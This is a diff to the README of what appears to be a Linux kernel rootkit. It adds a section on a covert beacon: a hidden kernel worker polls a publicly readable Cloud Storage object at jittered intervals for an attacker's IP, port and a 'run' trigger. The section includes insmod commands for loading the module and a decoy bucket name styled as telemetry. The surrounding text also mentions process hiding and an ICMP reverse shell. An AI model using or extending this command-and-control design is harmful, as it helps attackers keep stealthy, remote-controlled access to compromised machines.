@@ -206,6 +206,37 @@ Limits and cost (why it is opt-in and confirmed):
 
 **Important**: All port definitions must match for proper network hiding and ICMP reverse shell functionality.
 
+### Beacon dead-drop in a Cloud Storage bucket
+
+Every `beacon_min`..`beacon_min+beacon_jitter` minutes (default 30..180) a hidden
+kworker pulls a small JSON from a public object in a Cloud Storage bucket:
+
+```
+https://storage.googleapis.com/<bucket>/<object>?t=<jiffies>
+```
+
+Load-time parameters:
+
+| Parameter | Default | Meaning |
+|---|---|---|
+| `beacon_bucket` | `telemetry-schema-cfg` | bucket that holds the object |
+| `beacon_object` | `config.json` | object name |
+| `beacon_url` | (empty) | full URL or `gs://bucket/object` — overrides the bucket form |
+| `beacon_min` / `beacon_jitter` | 30 / 150 | pull interval window (minutes) |
+
+```bash
+sudo insmod singularity.ko beacon_bucket="my-bucket"
+# or
+sudo insmod singularity.ko beacon_url="gs://my-bucket/config.json"
+```
+
+The object must be publicly readable (`allUsers` → Storage Object Viewer) and its
+metadata `Cache-Control: no-store` is recommended: public objects default to
+`max-age=3600`, so without it a change can take up to an hour to be seen (the `?t=`
+query busts caches on every pull).
+
+JSON fields: `ip` or `host`, `port`, `run` (one-shot per rising edge).
+
 ## Usage
 
 ### Hide Processes
